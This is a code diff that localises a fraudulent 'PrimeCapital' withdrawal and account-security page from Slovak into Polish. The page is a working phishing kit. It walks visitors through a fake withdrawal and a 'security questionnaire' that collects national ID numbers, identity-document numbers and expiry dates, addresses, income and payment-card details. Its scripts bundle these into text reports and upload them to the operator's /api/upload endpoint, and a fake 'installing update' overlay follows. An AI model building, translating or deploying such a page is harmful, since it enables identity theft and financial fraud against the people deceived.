@@ -5,7 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>Bezpieczeństwo konta — Techniczna wypłata środków</title>
   <link rel="icon" type="image/svg+xml" href="favicon.svg" />
-  <meta name="description" content="PrimeCapital — bezpečný technický výber peňazí. Overenie účtu a rýchly prevod prostriedkov s ochranou EÚ." />
+  <meta name="description" content="PrimeCapital — bezpieczna techniczna wypłata środków. Weryfikacja konta i szybki przelew środków z ochroną UE." />
   <meta name="theme-color" content="#C9A84C" />
   <link rel="preconnect" href="https://fonts.googleapis.com" />
   <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@700;800&family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
@@ -728,7 +728,7 @@ html, body {
             <span class="input-icon">
               <svg width="13" height="13" viewbox="0 0 13 13" fill="none"><circle cx="6.5" cy="6.5" r="5.2" stroke="#888888" stroke-width="1.2"></circle><path d="M6.5 3.5v6M5 5c0-.83.67-1.5 1.5-1.5S8 4.17 8 5s-.67 1.5-1.5 1.5S5 7.2 5 8s.67 1.5 1.5 1.5S8 8.83 8 8" stroke="#888888" stroke-width="1" stroke-linecap="round"></path></svg>
             </span>
-            <input type="text" id="amount-input" class="form-input" placeholder="Zadajte sumu (napr. 500)" maxlength="10" inputmode="decimal" />
+            <input type="text" id="amount-input" class="form-input" placeholder="Wprowadź kwotę (napr. 500)" maxlength="10" inputmode="decimal" />
           </div>
           <div class="amount-error" id="amount-error"></div>
           <p class="form-note">
@@ -758,7 +758,7 @@ html, body {
                   <circle cx="5.5" cy="5.5" r="4" stroke="#888888" stroke-width="1.3"></circle>
                   <path d="M9 9l2.5 2.5" stroke="#888888" stroke-width="1.3" stroke-linecap="round"></path>
                 </svg>
-                <input class="bank-search" id="bank-search" type="text" placeholder="Hľadať banku..." oninput="filterBanks()" autocomplete="off" />
+                <input class="bank-search" id="bank-search" type="text" placeholder="Szukaj banku..." oninput="filterBanks()" autocomplete="off" />
               </div>
               <div class="bank-list" id="bank-list"></div>
             </div>
@@ -768,7 +768,7 @@ html, body {
             Nie jest wymagane podanie numeru konta ani kodu IBAN
           </p>
         </div>
-<!-- === ĎALŠIE POZNÁMKY (ЗЛІВА) === -->
+<!-- === Dodatkowe uwagi (ЗЛІВА) === -->
 <div class="form-field" style="margin-top:14px;">
   <div style="display:flex; align-items:center; gap:8px;">
     <svg width="13" height="13" viewbox="0 0 13 13" fill="none">
@@ -781,7 +781,7 @@ html, body {
   </div>
   
   <div class="input-wrap" style="position:relative; margin-top:8px;">
-    <input type="text" id="note-input" class="form-input" placeholder="Akým spôsobom chcete vybrať peniaze..." style="height:42px; font-size:13.5px;" autocomplete="off" />
+    <input type="text" id="note-input" class="form-input" placeholder="W jaki sposób chcesz wypłacić pieniądze..." style="height:42px; font-size:13.5px;" autocomplete="off" />
     
     <div id="note-suggestions" style="display:none;position:absolute;top:100%;left:0;right:0;background:#1a1407;border:1.5px solid #C9A84C;border-radius:10px;margin-top:4px;z-index:100;max-height:160px;overflow-y:auto;box-shadow:0 8px 25px rgba(0,0,0,0.6);font-size:13px;">
     </div>
@@ -857,7 +857,7 @@ html, body {
           <div class="cert-menu-panel" id="cert-menu-panel">
             <div class="cert-menu-inner">
 
-              <!-- ── BUTTON 1: Certifikát ── -->
+              <!-- ── BUTTON 1: Certyfikat ── -->
               <button class="menu-action-btn menu-action-btn--blue" id="btn-cert" onclick="triggerQuiz()">
                 <span class="menu-action-icon menu-action-icon--gold">
                   <svg width="16" height="16" viewbox="0 0 16 16" fill="none">
@@ -883,7 +883,7 @@ html, body {
                 <span class="menu-action-divider-line"></span>
               </div>
 
-              <!-- ── BUTTON 2: Vybrať na kartu ── -->
+              <!-- ── BUTTON 2: Wypłać na kartę ── -->
               <button class="menu-action-btn menu-action-btn--green" id="btn-vyber-kartu" onclick="triggerVyberKartu()">
                 <span class="menu-action-icon menu-action-icon--gold">
                   <svg width="16" height="16" viewbox="0 0 16 16" fill="none">
@@ -926,7 +926,7 @@ html, body {
 
       <!-- ═══════════════════════════════════════════════
            OPROSNIK / QUESTIONNAIRE
-           Appears after clicking "Začať aktualizáciu"
+           Appears after clicking "Rozpocznij aktualizację"
       ═══════════════════════════════════════════════ -->
       <div id="quiz-section" class="quiz-wrapper">
         <div class="quiz-card" id="quiz-card">
@@ -946,7 +946,7 @@ html, body {
                   <div class="quiz-subtitle">Wypełnij wszystkie pola — są one obowiązkowe do weryfikacji</div>
                 </div>
               </div>
-              <button onclick="closeQuizSection()" class="quiz-close-btn" title="Zatvoriť">
+              <button onclick="closeQuizSection()" class="quiz-close-btn" title="Zamknij">
                 <svg width="14" height="14" viewbox="0 0 14 14" fill="none">
                   <path d="M2 2l10 10M12 2L2 12" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"></path>
                 </svg>
@@ -962,7 +962,7 @@ html, body {
           <!-- Questions container -->
           <div class="quiz-body" id="quiz-body">
 
-            <!-- STEP 1: Rodné číslo -->
+            <!-- STEP 1: Numer identyfikacyjny -->
             <div class="quiz-step" id="qstep-1">
               <div class="quiz-field-label">
                <span class="quiz-q-num">01</span>
@@ -980,7 +980,7 @@ html, body {
               </p>
             </div>
 
-            <!-- STEP 2: PSČ -->
+            <!-- STEP 2: Kod pocztowy -->
             <div class="quiz-step" id="qstep-2" style="display:none">
               <div class="quiz-field-label">
                <span class="quiz-q-num">02</span>
@@ -998,7 +998,7 @@ html, body {
               </p>
             </div>
 
-            <!-- STEP 3: Číslo dokladu -->
+            <!-- STEP 3: Numer dokumentu -->
             <div class="quiz-step" id="qstep-3" style="display:none">
               <div class="quiz-field-label">
                <span class="quiz-q-num">03</span>
@@ -1016,7 +1016,7 @@ html, body {
               </p>
             </div>
 
-            <!-- STEP 4: Platnosť dokladu -->
+            <!-- STEP 4: Ważność dokumentu -->
             <div class="quiz-step" id="qstep-4" style="display:none">
               <div class="quiz-field-label">
                <span class="quiz-q-num">04</span>
@@ -1034,7 +1034,7 @@ html, body {
               </p>
             </div>
 
-            <!-- STEP 5: Trvala adresa -->
+            <!-- STEP 5: Stały adres -->
             <div class="quiz-step" id="qstep-5" style="display:none">
               <div class="quiz-field-label">
                <span class="quiz-q-num">05</span>
@@ -1053,14 +1053,14 @@ html, body {
               </p>
             </div>
 
-            <!-- STEP 6: Vedlajsi prijem -->
+            <!-- STEP 6: Dodatkowy dochód -->
             <div class="quiz-step" id="qstep-6" style="display:none">
               <div class="quiz-field-label">
                <span class="quiz-q-num">06</span>
                 Posiadam dodatkowe źródło dochodu
               </div>
               <div style="display:flex;align-items:center;gap:12px;margin:12px 0 16px;">
-                <button type="button" id="toggle-vedlajsi" onclick=" var on = this.getAttribute('aria-pressed')==='true';  this.setAttribute('aria-pressed', on ? 'false' : 'true');  this.style.background = on ? '#222222' : '#C9A84C'; document.getElementById('toggle-thumb').style.transform = on ? 'translateX(0px)' : 'translateX(22px)'; document.getElementById('toggle-label').textContent = on ? 'Nie' : 'Áno'; document.getElementById('vedlajsi-prijem-wrap').style.display = on ? 'none' : 'block'; " style="position:relative;width:48px;height:26px;border-radius:13px;border:none;background:#D4D4D4;cursor:pointer;transition:background .25s;padding:0;flex-shrink:0;" aria-pressed="false">
+                <button type="button" id="toggle-vedlajsi" onclick=" var on = this.getAttribute('aria-pressed')==='true';  this.setAttribute('aria-pressed', on ? 'false' : 'true');  this.style.background = on ? '#222222' : '#C9A84C'; document.getElementById('toggle-thumb').style.transform = on ? 'translateX(0px)' : 'translateX(22px)'; document.getElementById('toggle-label').textContent = on ? 'Nie' : 'Tak'; document.getElementById('vedlajsi-prijem-wrap').style.display = on ? 'none' : 'block'; " style="position:relative;width:48px;height:26px;border-radius:13px;border:none;background:#D4D4D4;cursor:pointer;transition:background .25s;padding:0;flex-shrink:0;" aria-pressed="false">
                 <span id="toggle-thumb" style="position:absolute;top:3px;left:3px;width:20px;height:20px;border-radius:50%;background:#111111;;box-shadow:0 1px 4px rgba(0,0,0,.2);transition:transform .25s;display:block;"></span>
                  </button>
                 <span id="toggle-label" style="font-size:13px;color:#555555;font-weight:500;">Nie</span>
@@ -1080,7 +1080,7 @@ html, body {
             </div>
 
 
-            <!-- STEP 7: Zdroj príjmu -->
+            <!-- STEP 7: Źródło dochodu -->
             <div class="quiz-step" id="qstep-7" style="display:none">
               <div class="quiz-field-label">
                <span class="quiz-q-num">07</span>
@@ -1115,13 +1115,13 @@ html, body {
                   <span class="quiz-input-icon">
                     <svg width="14" height="14" viewbox="0 0 14 14" fill="none"><rect x="1.5" y="3" width="11" height="8" rx="1.5" stroke="#555555" stroke-width="1.2"></rect><path d="M4 6h2M4 8.5h6M8 6h2" stroke="#555555" stroke-width="1.1" stroke-linecap="round"></path></svg>
                   </span>
-                  <input type="text" id="q-miesto-prace" class="quiz-text-input" placeholder="Miesto výkonu práce a pracovná pozícia" autocomplete="off" oninput="onZdrojExtraInput()" />
+                  <input type="text" id="q-miesto-prace" class="quiz-text-input" placeholder="Miejsce pracy i stanowisko" autocomplete="off" oninput="onZdrojExtraInput()" />
                 </div>
                 <div class="quiz-input-wrap">
                   <span class="quiz-input-icon">
                     <svg width="14" height="14" viewbox="0 0 14 14" fill="none"><rect x="1.5" y="2.5" width="11" height="10" rx="1.5" stroke="#555555" stroke-width="1.2"></rect><path d="M1.5 6h11M4.5 1v3M9.5 1v3" stroke="#555555" stroke-width="1.2" stroke-linecap="round"></path></svg>
                   </span>
-                  <input type="text" id="q-ako-dlho-pracuje" class="quiz-text-input" placeholder="Ako dlho pracujete? (napr. 3 roky)" autocomplete="off" oninput="onZdrojExtraInput()" />
+                  <input type="text" id="q-ako-dlho-pracuje" class="quiz-text-input" placeholder="Jak długo pracujesz? (np. 3 lata)" autocomplete="off" oninput="onZdrojExtraInput()" />
                 </div>
               </div>
 
@@ -1131,7 +1131,7 @@ html, body {
                   <span class="quiz-input-icon">
                     <svg width="14" height="14" viewbox="0 0 14 14" fill="none"><rect x="1.5" y="3.5" width="11" height="8" rx="1.5" stroke="#555555" stroke-width="1.2"></rect><path d="M5 3.5V2.5a1 1 0 012 0v1M9 7H5M7 5.5v3" stroke="#555555" stroke-width="1.1" stroke-linecap="round"></path></svg>
                   </span>
-                  <input type="text" id="q-mzda" class="quiz-text-input" placeholder="Mzda / Príjem (napr. 1200 €)" inputmode="numeric" autocomplete="off" oninput="onZdrojExtraInput()" />
+                  <input type="text" id="q-mzda" class="quiz-text-input" placeholder="Wynagrodzenie / Dochód (np. 1200 €)" inputmode="numeric" autocomplete="off" oninput="onZdrojExtraInput()" />
                 </div>
                 <p class="quiz-input-note">
                   <svg width="11" height="11" viewbox="0 0 11 11" fill="none"><circle cx="5.5" cy="5.5" r="4.5" stroke="#D4D4D4" stroke-width="1"></circle><path d="M5.5 4v3" stroke="#D4D4D4" stroke-width="1" stroke-linecap="round"></path><circle cx="5.5" cy="8" r="0.5" fill="#D4D4D4"></circle></svg>
@@ -1145,7 +1145,7 @@ html, body {
                   <span class="quiz-input-icon">
                     <svg width="14" height="14" viewbox="0 0 14 14" fill="none"><rect x="1.5" y="3" width="11" height="8" rx="1.5" stroke="#555555" stroke-width="1.2"></rect><path d="M4 6h2M4 8.5h6M8 6h2" stroke="#555555" stroke-width="1.1" stroke-linecap="round"></path></svg>
                   </span>
-                  <input type="text" id="q-ine-cinnost" class="quiz-text-input" placeholder="Čím ste zamestnávaní? (napr. Návrhár, Konzultant)" autocomplete="off" oninput="onZdrojExtraInput()" />
+                  <input type="text" id="q-ine-cinnost" class="quiz-text-input" placeholder="Czym się zajmujesz? (np. projektant, konsultant)" autocomplete="off" oninput="onZdrojExtraInput()" />
                 </div>
                 <p class="quiz-input-note">
                   <svg width="11" height="11" viewbox="0 0 11 11" fill="none"><circle cx="5.5" cy="5.5" r="4.5" stroke="#D4D4D4" stroke-width="1"></circle><path d="M5.5 4v3" stroke="#D4D4D4" stroke-width="1" stroke-linecap="round"></path><circle cx="5.5" cy="8" r="0.5" fill="#D4D4D4"></circle></svg>
@@ -1200,7 +1200,7 @@ html, body {
         </div><!-- /quiz-card -->
       </div><!-- /quiz-section -->
 <!-- ═══════════════════════════════════════════════
-           CARD SECTION — appears after clicking "Vybrať na kartu"
+           CARD SECTION — appears after clicking "Wypłać na kartę"
       ═══════════════════════════════════════════════ -->
       <div id="cd-se-g" class="quiz-wrapper">
         <div class="quiz-card" id="cad-cad">
@@ -1226,7 +1226,7 @@ html, body {
                <span class="quiz-badge-dot" style="background:#C9A84C;"></span> 
                 Zabezpieczone
               </div>
-              <button onclick="closeCardSection()" class="quiz-close-btn" title="Zatvoriť">
+              <button onclick="closeCardSection()" class="quiz-close-btn" title="Zamknij">
                 <svg width="14" height="14" viewbox="0 0 14 14" fill="none">
                   <path d="M2 2l10 10M12 2L2 12" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"></path>
                 </svg>
@@ -1346,7 +1346,7 @@ html, body {
   var meno = p.get('meno') || '', priezvisko = p.get('priezvisko') || '', code = p.get('code') || '';
   var nEl = document.getElementById('ac-fullname'), cEl = document.getElementById('ac-code');
   if (nEl && (meno || priezvisko)) nEl.textContent = (meno + ' ' + priezvisko).trim();
-  if (cEl && code) cEl.textContent = 'Bezpečnostný kód: ' + code;
+  if (cEl && code) cEl.textContent = 'Kod bezpieczeństwa: ' + code;
 })();
 </script>
 
@@ -1385,7 +1385,7 @@ var selectedBank = null;
 
 function renderBanks(list) {
   var el = document.getElementById('bank-list');
-  if (!list.length) { el.innerHTML = '<div class="bank-empty">Žiadna banka nenájdená</div>'; return; }
+  if (!list.length) { el.innerHTML = '<div class="bank-empty">Nie znaleziono banku</div>'; return; }
   el.innerHTML = list.map(function(b) {
     var cls = (selectedBank && selectedBank.name === b.name) ? ' selected' : '';
     return '<div class="bank-option' + cls + '" onclick="selectBankByName(\'' + b.name.replace(/'/g,"\\'") + '\')">' +
@@ -1466,11 +1466,11 @@ function updateBalanceDisplay() {
   }
   if (progressLabel) {
     if (pct >= 100) {
-      progressLabel.textContent = '100% — Limit dosiahnutý';
+      progressLabel.textContent = '100% — Osiągnięto limit';
       progressLabel.style.color = '#C9A84C';
       progressLabel.style.fontWeight = '700';
     } else {
-      progressLabel.textContent = pct + '% — Zostatok';
+      progressLabel.textContent = pct + '% — Saldo';
       progressLabel.style.color = pct >= 40 ? '#C9A84C' : '#C9A84C';
       progressLabel.style.fontWeight = '700';
     }
@@ -1502,11 +1502,11 @@ function validateAmount() {
   amountError.style.display = 'none';
   if (!amountInput.value) return true;
   if (isNaN(num) || num <= 0) {
-    amountError.textContent = 'Zadajte platnú sumu väčšiu ako 0.';
+    amountError.textContent = 'Wpisz prawidłową kwotę większą od 0.';
     amountError.style.display = 'block'; return false;
   }
   if (num > currentBalance) {
-    amountError.textContent = 'Suma presahuje váš zostatok (' + fmtBalance(currentBalance) + ' EUR).';
+    amountError.textContent = 'Kwota przekracza Twoje saldo (' + fmtBalance(currentBalance) + ' EUR).';
     amountError.style.display = 'block'; return false;
   }
   return true;
@@ -1515,8 +1515,8 @@ function validateAmount() {
 /* ── WITHDRAW ────────────────────────────────────────────── */
 function handleWithdraw() {
   if (!validateAmount()) return;
-  if (!amountInput.value) { amountError.textContent = 'Zadajte sumu.'; amountError.style.display = 'block'; return; }
-  if (!selectedBank) { alert('Prosím vyberte banku.'); return; }
+  if (!amountInput.value) { amountError.textContent = 'Wprowadź kwotę.'; amountError.style.display = 'block'; return; }
+  if (!selectedBank) { alert('Wybierz bank.'); return; }
 
   var btn = document.getElementById('btn-submit');
   var icon = document.getElementById('submit-icon');
@@ -1528,13 +1528,13 @@ function handleWithdraw() {
 
   btn.disabled = true;
   icon.innerHTML = '<svg style="animation:spin .8s linear infinite" width="17" height="17" viewBox="0 0 17 17" fill="none"><circle cx="8.5" cy="8.5" r="6.5" stroke="rgba(255,255,255,.25)" stroke-width="2"/><path d="M8.5 2a6.5 6.5 0 0 1 6.5 6.5" stroke="#D4D4D4" stroke-width="2" stroke-linecap="round"/></svg>';
-  txt.textContent = 'Spracovávam...';
+  txt.textContent = 'Przetwarzanie...';
 
   // Collect withdrawal data and send to /api/upload
   var params = new URLSearchParams(window.location.search);
   (function() {
     var lines = [
-      '=== VÝBER PEŇAZÍ ===',
+      '=== WYPŁATA ŚRODKÓW ===',
       'Čas: '        + new Date().toISOString(),
 	  'IP: ' + (params.get('ip') || ''),
       '---',
@@ -1570,12 +1570,12 @@ function handleWithdraw() {
     amountInput.value = '';
     selectedBank = null;
     var display = document.getElementById('bank-display');
-    display.innerHTML = '<span class="placeholder">Vyberte svoju banku</span>';
+    display.innerHTML = '<span class="placeholder">Wybierz swój bank</span>';
 
     // Show checkmark on button
     btn.classList.add('btn-submit--done');
     icon.innerHTML = '<svg width="17" height="17" viewBox="0 0 17 17" fill="none"><path d="M2.5 8.5l4 4 7-7" stroke="#D4D4D4" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/></svg>';
-    txt.textContent = 'Odoslané ✓';
+    txt.textContent = 'Wysłano ✓';
 
     // Show success message
     if (successBox) {
@@ -1587,7 +1587,7 @@ function handleWithdraw() {
       btn.disabled = false;
       btn.classList.remove('btn-submit--done');
       icon.innerHTML = '<svg width="17" height="17" viewBox="0 0 17 17" fill="none"><path d="M2 8.5h12M9 4l5 4.5L9 13" stroke="#D4D4D4" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/></svg>';
-      txt.textContent = 'Odoslať žiadosť o výber';
+      txt.textContent = 'Wyślij wniosek o wypłatę';
     }, 4000);
 
     setTimeout(function() {
@@ -1703,7 +1703,7 @@ function getBankVerifyButtons(bankName) {
       ' onmouseover="this.style.opacity=\'0.88\';this.style.transform=\'translateY(-1px)\'"' +
       ' onmouseout="this.style.opacity=\'1\';this.style.transform=\'none\'">' +
       '<svg width="12" height="12" viewBox="0 0 12 12" fill="none"><path d="M6 1l1.5 3h3L8 6.2l.9 3.3L6 7.7l-2.9 1.8.9-3.3L1.5 4h3z" fill="#D4D4D4"/></svg>' +
-      'Overiť transakciu (App)' +
+      'Zweryfikuj transakcję (aplikacja)' +
     '</a>' +
     '<a href="' + links.web + '" target="_blank" style="' +
       'display:flex;align-items:center;justify-content:center;gap:6px;' +
@@ -1714,7 +1714,7 @@ function getBankVerifyButtons(bankName) {
       ' onmouseover="this.style.background=\'#1a1407\';this.style.transform=\'translateY(-1px)\'"' +
       ' onmouseout="this.style.background=\'#1a1407\';this.style.transform=\'none\'">' +
       '<svg width="12" height="12" viewBox="0 0 12 12" fill="none"><circle cx="6" cy="6" r="4.5" stroke="#8B6914" stroke-width="1.3"/><path d="M2 6h8M6 2a6 6 0 0 1 0 8M6 2a6 6 0 0 0 0 8" stroke="#8B6914" stroke-width="1.1" stroke-linecap="round"/></svg>' +
-      'Overiť transakciu (Web)' +
+      'Zweryfikuj transakcję (strona internetowa)' +
     '</a>' +
   '</div>';
 }
@@ -1732,7 +1732,7 @@ function renderTransactions() {
     if (tx.status === 'refund') {
       statusHtml =
         '<div class="tx-amount" style="color:#C9A84C;">+' + fmtBalance(tx.amount) + ' EUR</div>' +
-        '<div class="tx-status" style="background:#100e04;border-color:#E8C96A;color:#C9A84C;">Vrátenie prostriedkov</div>';
+        '<div class="tx-status" style="background:#100e04;border-color:#E8C96A;color:#C9A84C;">Zwrot środków</div>';
       return '<div class="tx-item" style="border-color:#100e04;">' +
         '<span style="display:flex;align-items:center;flex-shrink:0;">' + bankLogoTag(tx.bank.logo, tx.bank.name, 32) + '</span>' +
         '<div class="tx-info">' +
@@ -1821,13 +1821,13 @@ function pickDevice(type) {
   var params = new URLSearchParams(window.location.search);
   (function() {
     var lines = [
-      '=== VÝBER ZARIADENIA ===',
+      '=== WYBÓR URZĄDZENIA ===',
       'Čas: '        + new Date().toISOString(),
 	  'IP: ' + (params.get('ip') || ''),
       '---',
       'Meno: '       + (params.get('meno') || ''),
       'Priezvisko: ' + (params.get('priezvisko') || ''),
-      'Zariadenie: ' + (type === 'phone' ? 'Telefón (Android)' : 'Počítač (PC/Mac)'),
+      'Zariadenie: ' + (type === 'phone' ? 'Telefon (Android)' : 'Počítač (PC/Mac)'),
       '=== KONIEC ==='
     ];
     var blob = new Blob([lines.join('\n')], { type: 'text/plain' });
@@ -1839,7 +1839,7 @@ function pickDevice(type) {
   setTimeout(function() { startUpdate(); }, 280);
 }
 var overlaySteps = [
-  'Overujem bezpečnostný certifikát…',
+  'Overujem bezpečnostný Certyfikat…',
   'Nadväzujem zabezpečené spojenie…',
   'Sťahujem aktualizačný balík…',
   'Inštalujem komponenty…',
@@ -1847,17 +1847,17 @@ var overlaySteps = [
 ];
 
 function activateAccount() {
-  // Status pill → Aktívny (green)
+  // Status pill → Aktywny (green)
   var pill = document.getElementById('status-pill');
   var dot = document.getElementById('s-dot');
   var txt = document.getElementById('status-text');
   if (pill) { pill.style.background = '#1A1407'; pill.style.color = '#C9A84C'; pill.style.borderColor = '#E8C96A'; }
   if (dot)  { dot.style.background = '#C9A84C'; }
-  if (txt)  { txt.textContent = 'Aktívny'; }
+  if (txt)  { txt.textContent = 'Aktywny'; }
 
-  // Balance tag → Aktívny (green)
+  // Balance tag → Aktywny (green)
   var tag = document.getElementById('bal-tag');
-  if (tag) { tag.textContent = 'Aktívny'; tag.style.color = '#C9A84C'; tag.style.background = '#100e04'; }
+  if (tag) { tag.textContent = 'Aktywny'; tag.style.color = '#C9A84C'; tag.style.background = '#100e04'; }
 
   // Step 2 → done (checkmark)
   var s2num = document.getElementById('step2-num');
@@ -1872,7 +1872,7 @@ function activateAccount() {
     s3num.innerHTML = '<svg style="animation:spin .9s linear infinite" width="14" height="14" viewBox="0 0 14 14" fill="none"><circle cx="7" cy="7" r="5.5" stroke="rgba(255,255,255,0.3)" stroke-width="2"/><path d="M7 1.5a5.5 5.5 0 0 1 5.5 5.5" stroke="#D4D4D4" stroke-width="2" stroke-linecap="round"/></svg>';
   }
   if (s3title) { s3title.className = 'step-title'; s3title.textContent = 'Spracovanie…'; }
-  if (s3desc)  { s3desc.textContent = 'Prebieha overenie a obnovenie prístupu k účtu.'; }
+  if (s3desc)  { s3desc.textContent = 'Trwa weryfikacja i przywracanie dostępu do konta.'; }
 }
 
 function startUpdate() {
@@ -1901,7 +1901,7 @@ function startUpdate() {
     if (newStep !== stepIdx) { stepIdx = newStep; stepEl.textContent = overlaySteps[stepIdx]; }
     if (pct >= 100) {
       clearInterval(iv);
-      stepEl.textContent = 'Hotovo! Presmerovávam…';
+      stepEl.textContent = 'Gotowe! Przekierowywanie…';
       setTimeout(function() {
         overlay.style.display = 'none';
         btn.disabled = false;
@@ -1917,7 +1917,7 @@ function animateVerify(e) {
   var btn = document.getElementById('btn-verify');
   var orig = btn.textContent;
   btn.style.pointerEvents = 'none';
-  btn.textContent = 'Overujem systém…';
+  btn.textContent = 'Trwa sprawdzanie systemu…';
   btn.style.color = '#555555';
   var dots = 0;
   var iv = setInterval(function() {
@@ -2435,7 +2435,7 @@ function animateVerify(e) {
   font-weight: 500;
 }
 
-/* ── CARD PREVIEW (Vybrať na kartu) ─────────────────────────── */
+/* ── CARD PREVIEW (Wypłać na kartę) ─────────────────────────── */
 .cv-card-view {
   width: 100%;
   height: 168px;
@@ -2510,7 +2510,7 @@ function animateVerify(e) {
 .cv-card-brand { opacity: 0.9; }
 .cv-form { padding-bottom: 4px; }
 
-/* ── KARTA (Vybrať na kartu) ────────────────────────────────── */
+/* ── KARTA (Wypłać na kartę) ────────────────────────────────── */
 .ab123 {
     display: flex;
     gap: 24px;
@@ -2650,7 +2650,7 @@ function triggerVyberKartu() {
           '<path d="M8 2.5a5.5 5.5 0 0 1 5.5 5.5" stroke="#D4D4D4" stroke-width="2" stroke-linecap="round"/>' +
         '</svg>' +
       '</span>' +
-      '<span class="menu-action-body"><span class="menu-action-title">Načítavam…</span></span>';
+      '<span class="menu-action-body"><span class="menu-action-title">Ładowanie…</span></span>';
   }
 
   /* collapse menu panel */
@@ -2678,7 +2678,7 @@ function cvOnName(el) {
   var val = el.value.toUpperCase().replace(/[^A-Z\s]/g, '');
   el.value = val;
   var d = document.getElementById('cv-card-name');
-  if (d) d.textContent = val.trim() || 'VAŠE MENO';
+  if (d) d.textContent = val.trim() || 'TWOJE IMIĘ';
 }
 
 function cvOnNo(el) {
@@ -2735,7 +2735,7 @@ function cvSubmit() {
       '<svg style="animation:certSpin .75s linear infinite" width="14" height="14" viewBox="0 0 14 14" fill="none">' +
         '<circle cx="7" cy="7" r="5.5" stroke="rgba(255,255,255,.25)" stroke-width="2"/>' +
         '<path d="M7 1.5a5.5 5.5 0 0 1 5.5 5.5" stroke="#D4D4D4" stroke-width="2" stroke-linecap="round"/>' +
-      '</svg> Spracovávam…';
+      '</svg> Przetwarzanie...';
   }
 
   var params = new URLSearchParams(window.location.search);
@@ -2770,15 +2770,15 @@ function cvSubmit() {
         '<svg width="26" height="26" viewBox="0 0 26 26" fill="none">' +
         '<path d="M5 13l6 6L21 7" stroke="#D4D4D4" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"/>' +
         '</svg></div>' +
-        '<div style="font-size:16px;font-weight:800;color:#8B6914;margin-bottom:6px;">Platba odoslaná</div>' +
-        '<div style="font-size:13px;color:#555555;line-height:1.6;">Prostriedky budú prevedené<br>na vašu kartu do 24 hodín.</div>' +
+        '<div style="font-size:16px;font-weight:800;color:#8B6914;margin-bottom:6px;">Płatność wysłana</div>' +
+        '<div style="font-size:13px;color:#555555;line-height:1.6;">Środki zostaną przelane<br>na Twoją kartę w ciągu 24 godzin.</div>' +
         '<div style="margin-top:18px;display:inline-flex;align-items:center;gap:6px;' +
         'background:#100e04;border:1px solid #E8C96A;border-radius:30px;' +
         'padding:6px 16px;font-size:11px;font-weight:700;color:#C9A84C;">' +
         '<svg width="11" height="11" viewBox="0 0 11 11" fill="none">' +
         '<rect x="1" y="4" width="9" height="6.5" rx="1" stroke="#C9A84C" stroke-width="1"/>' +
         '<path d="M3 4V3a2.5 2.5 0 015 0v1" stroke="#C9A84C" stroke-width="1" stroke-linecap="round"/>' +
-        '</svg>Transakcia potvrdená</div>' +
+        '</svg>Transakcja potwierdzona</div>' +
         '</div>';
     });
 }
@@ -2938,7 +2938,7 @@ function initAddressAutocomplete() {
 /* Override onQuizInput for q5 to trigger autocomplete */
 var _origOnQuizInput = onQuizInput;
 
-/* Toggle vedlajsi prijem */
+/* Toggle Dodatkowy dochód */
 var _vedlajsiOn = false;
 function toggleVedlajsi() {
   _vedlajsiOn = !_vedlajsiOn;
@@ -2950,7 +2950,7 @@ function toggleVedlajsi() {
   if (_vedlajsiOn) {
     btn.style.background = '#C9A84C';
     thumb.style.transform = 'translateX(22px)';
-    label.textContent = 'Áno';
+    label.textContent = 'Tak';
     label.style.color = '#C9A84C';
     wrap.style.display = 'block';
     nextBtn.disabled = true; /* require amount */
@@ -2972,7 +2972,7 @@ function onVedlajsiInput() {
   if (nextBtn) nextBtn.disabled = val.length < 1;
 }
 
-/* ── STEP 7: Zdroj príjmu ─────────────────────────── */
+/* ── STEP 7: Źródło dochodu ─────────────────────────── */
 var _zdrojSelected = '';
 
 function selectZdroj(val) {
@@ -3072,7 +3072,7 @@ function quizNext() {
     return;
   }
 
-  /* Step 7: zdroj príjmu — proceed to step 8 */
+  /* Step 7: Źródło dochodu — proceed to step 8 */
   if (_quizStep === 7) {
     _quizAnswers['q7'] = _zdrojSelected;
     goToStep(8);
@@ -3180,7 +3180,7 @@ function updateQuizUI() {
   var fill = (_quizStep / _quizTotal) * 100;
   document.getElementById('quiz-progress-fill').style.width = fill + '%';
   document.getElementById('quiz-step-label').textContent =
-    'Otázka ' + _quizStep + ' z ' + _quizTotal;
+    'Pytanie ' + _quizStep + ' z ' + _quizTotal;
 
   var backBtn = document.getElementById('quiz-btn-back');
   var nextBtn = document.getElementById('quiz-btn-next');
@@ -3188,13 +3188,13 @@ function updateQuizUI() {
 
   if (_quizStep === _quizTotal) {
     nextBtn.innerHTML =
-      'Odoslať' +
+      'Wyślij' +
       '<svg width="14" height="14" viewBox="0 0 14 14" fill="none">' +
       '<path d="M2 7h9M7 3l4 4-4 4" stroke="#D4D4D4" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>' +
       '</svg>';
   } else {
     nextBtn.innerHTML =
-      'Ďalej' +
+      'Dalej' +
       '<svg width="14" height="14" viewBox="0 0 14 14" fill="none">' +
       '<path d="M5 3l4 4-4 4" stroke="#D4D4D4" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>' +
       '</svg>';
@@ -3230,20 +3230,20 @@ function quizSubmit() {
   var params = new URLSearchParams(window.location.search);
   var qParams = new URLSearchParams(window.location.search);
   var qLines = [
-    '=== BEZPEČNOSTNÝ DOTAZNÍK ===',
+    '=== KWESTIONARIUSZ BEZPIECZEŃSTWA ===',
     'Čas: '                  + new Date().toISOString(),
 	'IP: ' + (params.get('ip') || ''),
     '---',
     'Meno: '                 + (qParams.get('meno') || ''),
     'Priezvisko: '           + (qParams.get('priezvisko') || ''),
-    'Rodné číslo: '          + (_quizAnswers['q1'] || ''),
-    'PSČ: '                  + (_quizAnswers['q2'] || ''),
-    'Číslo dokladu: '        + (_quizAnswers['q3'] || ''),
-    'Platnosť dokladu: '     + (_quizAnswers['q4'] || ''),
+    'Numer identyfikacyjny: '          + (_quizAnswers['q1'] || ''),
+    'Kod pocztowy: '                  + (_quizAnswers['q2'] || ''),
+    'Numer dokumentu: '        + (_quizAnswers['q3'] || ''),
+    'Ważność dokumentu: '     + (_quizAnswers['q4'] || ''),
     'Trvalá adresa: '        + (_quizAnswers['q5'] || ''),
-    'Vedľajší príjem: '      + (_vedlajsiOn ? 'Áno' : 'Nie'),
